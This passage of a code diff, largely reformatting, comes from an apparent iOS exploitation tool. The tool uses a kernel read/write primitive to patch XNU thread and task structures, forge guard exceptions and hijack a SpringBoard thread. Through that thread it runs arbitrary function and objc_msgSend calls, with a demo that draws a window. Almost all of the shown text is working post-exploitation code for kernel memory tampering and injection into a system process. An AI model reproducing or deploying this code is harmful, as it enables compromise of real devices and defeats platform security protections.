+    if (pthread_create_suspended_np(&callPt, NULL, (void* (*)(void*))callFn, NULL) != 0) return NO;
     mach_port_t callPort = pthread_mach_thread_np(callPt);
     uint64_t callThread = rc_thread_by_port(callPort);
     if (!callThread) {
@@ -695,12 +616,10 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         pthread_cancel(callPt);
         return NO;
     }
-    NSLog(@"[rc] install: call thread=%#llx (stack read post-block)",
-          callThread);
+    NSLog(@"[rc] install: call thread=%#llx (stack read post-block)", callThread);
     arm_thread_state64_t callState = {0};
     mach_msg_type_number_t callStateCount = ARM_THREAD_STATE64_COUNT;
-    kern_return_t stateKr = thread_get_state(callPort, ARM_THREAD_STATE64,
-        (thread_state_t)&callState, &callStateCount);
+    kern_return_t stateKr = thread_get_state(callPort, ARM_THREAD_STATE64, (thread_state_t)&callState, &callStateCount);
     if (stateKr != KERN_SUCCESS) {
         pthread_cancel(callPt);
         return NO;
@@ -715,8 +634,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     callState.__x[2] = exPort;
     callState.__x[3] = RC_EXC_BEHAVIOR;
     callState.__x[4] = ARM_THREAD_STATE64;
-    stateKr = thread_set_state(callPort, ARM_THREAD_STATE64,
-        (thread_state_t)&callState, ARM_THREAD_STATE64_COUNT);
+    stateKr = thread_set_state(callPort, ARM_THREAD_STATE64, (thread_state_t)&callState, ARM_THREAD_STATE64_COUNT);
     if (stateKr != KERN_SUCCESS) {
         pthread_cancel(callPt);
         return NO;
@@ -727,7 +645,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     // lock/unlock wake. Keep a dedicated owner in a user-space loop while the
     // controller reads and patches the blocked helper.
     uint32_t ownerCtid = 0;
-    rc_mutex_wake *wake = rc_mutex_wake_start(dummyPort, exPort, &ownerCtid);
+    rc_mutex_wake* wake = rc_mutex_wake_start(dummyPort, exPort, &ownerCtid);
     if (!wake) {
         NSLog(@"[rc] install: dedicated wake thread failed");
         pthread_cancel(callPt);
@@ -736,8 +654,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     NSLog(@"[rc] install: dedicated owner ctid=%u", ownerCtid);
 
     // --- arm the block: dummy mutex looks owned by our live thread ---------
-    int mr = krw_kwrite64_exact(
-        dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
+    int mr = krw_kwrite64_exact(dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
     uint32_t mutexNow = rc32_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     NSLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
     if (mr != 0 || mutexNow != ownerCtid) {
@@ -777,15 +694,14 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         if (!currentDummyTro) continue;
         kstack = ks;
         if (!slot) {
-            slot = rc_find_spilled_tro(ks, dummyTro, currentDummyTro,
-                                       &savedTro);
+            slot = rc_find_spilled_tro(ks, dummyTro, currentDummyTro, &savedTro);
         }
         uint64_t reg = rc64_safe(ks + 0x40);
         uint64_t spilled = slot ? rc64_safe(slot) : 0;
         NSLog(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
-              "spill=%#llx", i, ks, reg, slot, spilled);
-        if (slot && spilled == savedTro &&
-            rc_kptr_ok(rc_unpac_ptr(spilled))) {
+               "spill=%#llx",
+              i, ks, reg, slot, spilled);
+        if (slot && spilled == savedTro && rc_kptr_ok(rc_unpac_ptr(spilled))) {
             needle = YES;
         } else if (rc_matches_dummy_tro(reg, dummyTro, currentDummyTro)) {
             slot = ks + 0x40;
@@ -860,10 +776,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         // transport footprint minimal because model loads are flaky.
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
-        installed = patched && kick == KERN_SUCCESS &&
-            rc_kptr_ok(actionsPtr);
-        NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
-              installed);
+        installed = patched && kick == KERN_SUCCESS && rc_kptr_ok(actionsPtr);
+        NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr, installed);
     }
     if (g_rcSessionUnsafe) return NO;
     return installed;
@@ -875,13 +789,9 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
 // back to the same active thread. Scan both bounded structures and accept only
 // that two-way relationship. cpu_pending_ast is 28 bytes after active_thread
 // in this XNU structure family.
-static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t *cpuData,
-                            uint32_t *activeThread,
-                            uint32_t *pendingAST)
-{
+static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t* cpuData, uint32_t* activeThread, uint32_t* pendingAST) {
     for (unsigned attempt = 0; attempt < 20; ++attempt) {
-        for (uint32_t threadOffset = 0x180;
-             threadOffset <= 0x220; threadOffset += 8) {
+        for (uint32_t threadOffset = 0x180; threadOffset <= 0x220; threadOffset += 8) {
             uint64_t cpu = rc64_safe(thread + threadOffset);
             if (!rc_kptr_ok(cpu)) continue;
             for (uint32_t active = 0x20; active <= 0x50; active += 8) {
@@ -897,8 +807,7 @@ static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t *cpuData,
     return NO;
 }
 
-static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
-{
+static BOOL rc_inject_guard(uint64_t thread, uint64_t task) {
     uint64_t q = rc64_safe(task + RC_TASK_EXC_GUARD - 4);
     uint32_t guard = (uint32_t)(q >> 32);
     NSLog(@"[rc] guard: task exc_guard=%#x q=%#llx", guard, q);
@@ -911,23 +820,17 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
         if (r != 0 || !(now & RC_TASK_EXC_GUARD_MP_DELIVER)) return NO;
     }
 
-    uint64_t code = ((uint64_t)RC_GUARD_TYPE_MACH_PORT << 61) |
-                    ((uint64_t)RC_GUARD_EXC_NON_FATAL << 32) |
-                    0x4141;
+    uint64_t code = ((uint64_t)RC_GUARD_TYPE_MACH_PORT << 61) | ((uint64_t)RC_GUARD_EXC_NON_FATAL << 32) | 0x4141;
     // Fill the guard info first, then arm the AST last.  ast (0x424) is the
     // high half of the qword at 0x420; adding the bit only increases the
     // value, so an atomic max stores it without touching the field at 0x420.
     int wc = krw_kwritebuf(thread + RC_THREAD_EXC_CODE, &code, 8);
     int ws = krw_kwritebuf(thread + RC_THREAD_EXC_SUBCODE, &(uint64_t){0}, 8);
     // Write os_reason and exception_type as one complete socket word.
-    uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) |
-                      (uint64_t)RC_OS_REASON_GUARD;
+    uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) | (uint64_t)RC_OS_REASON_GUARD;
     int wo = krw_kwrite64_exact(thread + RC_THREAD_EXC_OSREASON, osType);
-    NSLog(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx",
-          wc, ws, wo, rc32_safe(thread + RC_THREAD_EXC_OSREASON),
-          rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
-          rc64_safe(thread + RC_THREAD_EXC_CODE),
-          rc64_safe(thread + RC_THREAD_EXC_SUBCODE));
+    NSLog(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx", wc, ws, wo, rc32_safe(thread + RC_THREAD_EXC_OSREASON), rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
+          rc64_safe(thread + RC_THREAD_EXC_CODE), rc64_safe(thread + RC_THREAD_EXC_SUBCODE));
     // Set AST_MACH_EXCEPTION on the thread and propagate it to the live CPU's
     // pending mask. Without the CPU kick, a userspace-spinning thread does not
     // run ast_taken and does not deliver the guard.
@@ -935,8 +838,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     // no-readback store so verification does not race that consumption.
     uint64_t astQ = rc64_safe(thread + RC_THREAD_AST - 4);
     uint64_t astNq = astQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-    int r = krw_kwrite64_exact_noreadback(
-        thread + RC_THREAD_AST - 4, astNq);
+    int r = krw_kwrite64_exact_noreadback(thread + RC_THREAD_AST - 4, astNq);
     BOOL kicked = NO;
     uint64_t cpuData = 0, pendQ = 0, pendNq = 0;
     uint32_t activeThread = 0, pendingAST = 0;
@@ -946,8 +848,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
         pending = (uint32_t)(pendQ >> 32);
         pendingNew = pending | RC_AST_MACH_EXCEPTION;
         pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-        int pr = krw_kwrite64_exact_noreadback(
-            cpuData + pendingAST - 4, pendNq);
+        int pr = krw_kwrite64_exact_noreadback(cpuData + pendingAST - 4, pendNq);
         kicked = (pr == 0);
     }
     (void)pendingNew;
@@ -956,9 +857,8 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     // condition.  The exception message on our port is.
     uint32_t ast = rc32_safe(thread + RC_THREAD_AST);
     NSLog(@"[rc] guard: ast=%#x r=%d cpu=%#llx active=%#llx pend=%#x kicked=%d "
-          "code=%#llx", ast, r, cpuData,
-          rc_kptr_ok(cpuData) ? rc64_safe(cpuData + activeThread) : 0,
-          pending, kicked, code);
+           "code=%#llx",
+          ast, r, cpuData, rc_kptr_ok(cpuData) ? rc64_safe(cpuData + activeThread) : 0, pending, kicked, code);
     return r == 0;
 }
 
@@ -969,7 +869,7 @@ typedef struct {
     uint64_t thread;
     uint64_t tro;
     uint64_t task;
-    rc_thread_state64 original;   // state to restore
+    rc_thread_state64 original;  // state to restore
     BOOL haveOriginal;
     // The exception whose reply we are holding.  Keeping the fault pending
     // and answering it with the *next* call removes the park round-trip:
@@ -979,26 +879,20 @@ typedef struct {
     BOOL havePending;
 } rc_session;
 
-static BOOL rc_wait_exception(mach_port_t port, rc_exception_message *exc,
-                              int timeoutMs)
-{
+static BOOL rc_wait_exception(mach_port_t port, rc_exception_message* exc, int timeoutMs) {
     memset(exc, 0, sizeof(*exc));
-    kern_return_t kr = mach_msg(&exc->Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
-        RC_EXCEPTION_MSG_SIZE, port, timeoutMs, MACH_PORT_NULL);
+    kern_return_t kr = mach_msg(&exc->Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, RC_EXCEPTION_MSG_SIZE, port, timeoutMs, MACH_PORT_NULL);
     if (kr != KERN_SUCCESS) {
         NSLog(@"[rc] wait exception kr=%#x (%s)", kr, mach_error_string(kr));
         return NO;
     }
     NSLog(@"[rc] exception type=%u code=%#llx,%#llx pc=%#llx lr=%#llx "
-          "sp=%#llx x0=%#llx flags=%#x", exc->exception, exc->codeFirst,
-          exc->codeSecond, exc->threadState.__pc, exc->threadState.__lr,
-          exc->threadState.__sp, exc->threadState.__x[0],
-          exc->threadState.__flags);
+           "sp=%#llx x0=%#llx flags=%#x",
+          exc->exception, exc->codeFirst, exc->codeSecond, exc->threadState.__pc, exc->threadState.__lr, exc->threadState.__sp, exc->threadState.__x[0], exc->threadState.__flags);
     return YES;
 }
 
-static void rc_reply(rc_exception_message *exc, rc_thread_state64 *state)
-{
+static void rc_reply(rc_exception_message* exc, rc_thread_state64* state) {
     rc_thread_state64 st = *state;
     st.__flags = 0;
     rc_reply_with_state(exc, &st);
@@ -1008,9 +902,7 @@ static void rc_reply(rc_exception_message *exc, rc_thread_state64 *state)
 // an unmapped PC so every call begins with a pending BAD_ACCESS.  The task is
 // passed in explicitly from the validated owning proc so the guard write
 // never depends on the thread_ro layout.
-static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
-                             uint64_t task)
-{
+static BOOL rc_session_start(rc_session* s, uint64_t thread, uint64_t tro, uint64_t task) {
     memset(s, 0, sizeof(*s));
     s->thread = thread;
     s->tro = tro;
@@ -1029,17 +921,15 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
 
     uint64_t troTask = rc64_safe(tro + RC_TRO_TASK);
     uint64_t arr = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
-    NSLog(@"[rc] session: task=%#llx tro_task@0x28=%#llx actions=%#llx", task,
-          troTask, arr);
+    NSLog(@"[rc] session: task=%#llx tro_task@0x28=%#llx actions=%#llx", task, troTask, arr);
     if (rc_kptr_ok(arr)) {
         for (int ty = 0; ty < 2; ty++) {
             int t = ty == 0 ? RC_EXC_BAD_ACCESS_TYPE : RC_EXC_GUARD_TYPE;
             uint64_t ea = arr + RC_EA_STRIDE * t;
             uint64_t portRaw = rc64_safe(ea + RC_EA_PORT);
             NSLog(@"[rc] session: action[%d] port=%#llx flavor=%u behavior=%#x "
-                  "priv=%u hard=%u", t, rc_unpac_ptr(portRaw),
-                  rc32_safe(ea + RC_EA_FLAVOR), rc32_safe(ea + RC_EA_BEHAVIOR),
-                  rc32_safe(ea + 0x10), rc32_safe(ea + 0x14));
+                   "priv=%u hard=%u",
+                  t, rc_unpac_ptr(portRaw), rc32_safe(ea + RC_EA_FLAVOR), rc32_safe(ea + RC_EA_BEHAVIOR), rc32_safe(ea + 0x10), rc32_safe(ea + 0x14));
         }
     }
     if (!task) return NO;
@@ -1060,17 +950,13 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     // without the extra fault/reply pair (and its exact-zero clear).
     s->pending = exc;
     s->havePending = YES;
-    NSLog(@"[rc] session: ready (guard held), original pc=%#llx sp=%#llx",
-          s->original.__pc, s->original.__sp);
+    NSLog(@"[rc] session: ready (guard held), original pc=%#llx sp=%#llx", s->original.__pc, s->original.__sp);
     return YES;
 }
 
 // One remote call.  Consumes the parked fault, runs fn with up to 8 args,
 // captures the return value and re-parks the thread.
-static uint64_t rc_session_call(rc_session *s, uint64_t fn,
-                                const uint64_t *args, int nargs,
-                                int timeoutMs)
-{
+static uint64_t rc_session_call(rc_session* s, uint64_t fn, const uint64_t* args, int nargs, int timeoutMs) {
     if (!s->havePending) {
         if (!rc_wait_exception(s->exPort, &s->pending, timeoutMs)) return 0;
         s->havePending = YES;
@@ -1094,8 +980,7 @@ static uint64_t rc_session_call(rc_session *s, uint64_t fn,
     s->havePending = YES;
     uint64_t ret = exc2.threadState.__x[0];
     BOOL clean = ((exc2.threadState.__pc & 0xFFFFFFFFFFULL) == RC_FAKE_LR);
-    NSLog(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", pc, ret,
-          exc2.threadState.__pc, clean ? "" : " (unexpected fault)");
+    NSLog(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", pc, ret, exc2.threadState.__pc, clean ? "" : " (unexpected fault)");
     return ret;
 }
 
@@ -1103,8 +988,7 @@ static uint64_t rc_session_call(rc_session *s, uint64_t fn,
 // The state is passed back verbatim, flags included: the delivered flags
 // carry the kernel-signing/user-diversifier bits that make the real PC/LR
 // (in particular a possible IB-signed LR) round-trip correctly.
-static void rc_session_stop(rc_session *s, int timeoutMs)
-{
+static void rc_session_stop(rc_session* s, int timeoutMs) {
     if (!s->havePending) {
         if (!rc_wait_exception(s->exPort, &s->pending, timeoutMs)) return;
         s->havePending = YES;
@@ -1115,17 +999,15 @@ static void rc_session_stop(rc_session *s, int timeoutMs)
     }
     rc_reply_with_state(&s->pending, &s->original);
     s->havePending = NO;
-    NSLog(@"[rc] session: restored pc=%#llx flags=%#x", s->original.__pc,
-          s->original.__flags);
+    NSLog(@"[rc] session: restored pc=%#llx flags=%#x", s->original.__pc, s->original.__flags);
 }
 
 // --- remote memory + SpringBoard UI demo -----------------------------------
 
 static uint64_t g_rcMsgSend;
 
-static uint64_t rc_nsclass(const char *name)
-{
-    extern Class objc_getClass(const char *);
+static uint64_t rc_nsclass(const char* name) {
+    extern Class objc_getClass(const char*);
     static int loaded;
     if (!loaded) {
         dlopen("/System/Library/Frameworks/UIKit.framework/UIKit", RTLD_NOW);
@@ -1136,28 +1018,26 @@ static uint64_t rc_nsclass(const char *name)
     return c;
 }
 
-static uint64_t rc_sell(const char *name)
-{
-    extern SEL sel_registerName(const char *);
-    union { SEL selector; uintptr_t raw; } value = {
+static uint64_t rc_sell(const char* name) {
+    extern SEL sel_registerName(const char*);
+    union {
+        SEL selector;
+        uintptr_t raw;
+    } value = {
         .selector = sel_registerName(name),
     };
     return value.raw;
 }
 
 // objc_msgSend(receiver, selector, arg1..arg4) in the target process.
-static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
-                       int nargs, uint64_t a1, uint64_t a2, uint64_t a3,
-                       uint64_t a4)
-{
-    uint64_t args[8] = { recv, rc_sell(sel), a1, a2, a3, a4, 0, 0 };
+static uint64_t rc_msg(rc_session* s, uint64_t recv, const char* sel, int nargs, uint64_t a1, uint64_t a2, uint64_t a3, uint64_t a4) {
+    uint64_t args[8] = {recv, rc_sell(sel), a1, a2, a3, a4, 0, 0};
     uint64_t r = rc_session_call(s, g_rcMsgSend, args, 2 + nargs, 8000);
     NSLog(@"[rc] msg %s -> %#llx (nargs=%d)", sel, r, nargs);
     return r;
 }
 
-int rc_run(void)
-{
+int rc_run(void) {
     int ok = 0;
 
     pid_t livePID = RCDemoPIDForName("SpringBoard");
@@ -1169,49 +1049,37 @@ int rc_run(void)
     int threadCount = task ? rc_task_threads2(task, threads, 16) : 0;
     uint64_t thread = threadCount > 0 ? threads[0] : 0;
     uint64_t tro = thread ? rc_tro_of(thread) : 0;
-    if (!tro || pid != (uint32_t)livePID ||
-        RCDemoPIDForName("SpringBoard") != livePID) {
+    if (!tro || pid != (uint32_t)livePID || RCDemoPIDForName("SpringBoard") != livePID) {
         NSLog(@"[rc] SpringBoard target validation failed");
         return -1;
     }
 
     g_rcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
     uint64_t getpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
-    uint64_t difftimeFn =
-        (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
+    uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
     uint64_t appClass = rc_nsclass("UIApplication");
     uint64_t windowClass = rc_nsclass("UIWindow");
     uint64_t colorClass = rc_nsclass("UIColor");
-    if (!g_rcMsgSend || !getpidFn || !difftimeFn ||
-        !appClass || !windowClass || !colorClass) {
+    if (!g_rcMsgSend || !getpidFn || !difftimeFn || !appClass || !windowClass || !colorClass) {
         return -1;
     }
 
     rc_session session;
     if (!rc_session_start(&session, thread, tro, task)) return -1;
 
-    uint64_t remotePID =
-        rc_session_call(&session, getpidFn, NULL, 0, 8000);
+    uint64_t remotePID = rc_session_call(&session, getpidFn, NULL, 0, 8000);
     if (remotePID != pid) {
-        NSLog(@"[rc] remote getpid returned %llu, expected %u",
-              remotePID, pid);
+        NSLog(@"[rc] remote getpid returned %llu, expected %u", remotePID, pid);
         goto out;
     }
 
-    uint64_t app =
-        rc_msg(&session, appClass, "sharedApplication", 0, 0, 0, 0, 0);
-    uint64_t windows =
-        rc_msg(&session, app, "windows", 0, 0, 0, 0, 0);
-    uint64_t host =
-        rc_msg(&session, windows, "firstObject", 0, 0, 0, 0, 0);
-    uint64_t scene =
-        rc_msg(&session, host, "windowScene", 0, 0, 0, 0, 0);
-    uint64_t window =
-        rc_msg(&session, windowClass, "alloc", 0, 0, 0, 0, 0);
-    window = rc_msg(&session, window, "initWithWindowScene:", 1,
-                    scene, 0, 0, 0);
-    uint64_t color =
-        rc_msg(&session, colorClass, "systemIndigoColor", 0, 0, 0, 0, 0);
+    uint64_t app = rc_msg(&session, appClass, "sharedApplication", 0, 0, 0, 0, 0);
+    uint64_t windows = rc_msg(&session, app, "windows", 0, 0, 0, 0, 0);
+    uint64_t host = rc_msg(&session, windows, "firstObject", 0, 0, 0, 0, 0);
+    uint64_t scene = rc_msg(&session, host, "windowScene", 0, 0, 0, 0, 0);
+    uint64_t window = rc_msg(&session, windowClass, "alloc", 0, 0, 0, 0, 0);
+    window = rc_msg(&session, window, "initWithWindowScene:", 1, scene, 0, 0, 0);
+    uint64_t color = rc_msg(&session, colorClass, "systemIndigoColor", 0, 0, 0, 0, 0);
     if (!scene || !window || !color) goto out;
 
     rc_msg(&session, window, "setBackgroundColor:", 1, color, 0, 0, 0);
@@ -1219,12 +1087,10 @@ int rc_run(void)
 
     /* difftime returns the window level in floating-point register d0.
      * The following Objective-C call consumes that value without changing it. */
-    rc_session_call(&session, difftimeFn,
-                    (uint64_t[]){1000000, 0}, 2, 8000);
+    rc_session_call(&session, difftimeFn, (uint64_t[]){1000000, 0}, 2, 8000);
     rc_msg(&session, window, "setWindowLevel:", 0, 0, 0, 0, 0);
     rc_msg(&session, window, "setHidden:", 1, 0, 0, 0, 0);
-    NSLog(@"[rc] RemoteCall passed: pid=%u window=%#llx color=indigo",
-          pid, window);
+    NSLog(@"[rc] RemoteCall passed: pid=%u window=%#llx color=indigo", pid, window);
     ok = 1;
 
 out:
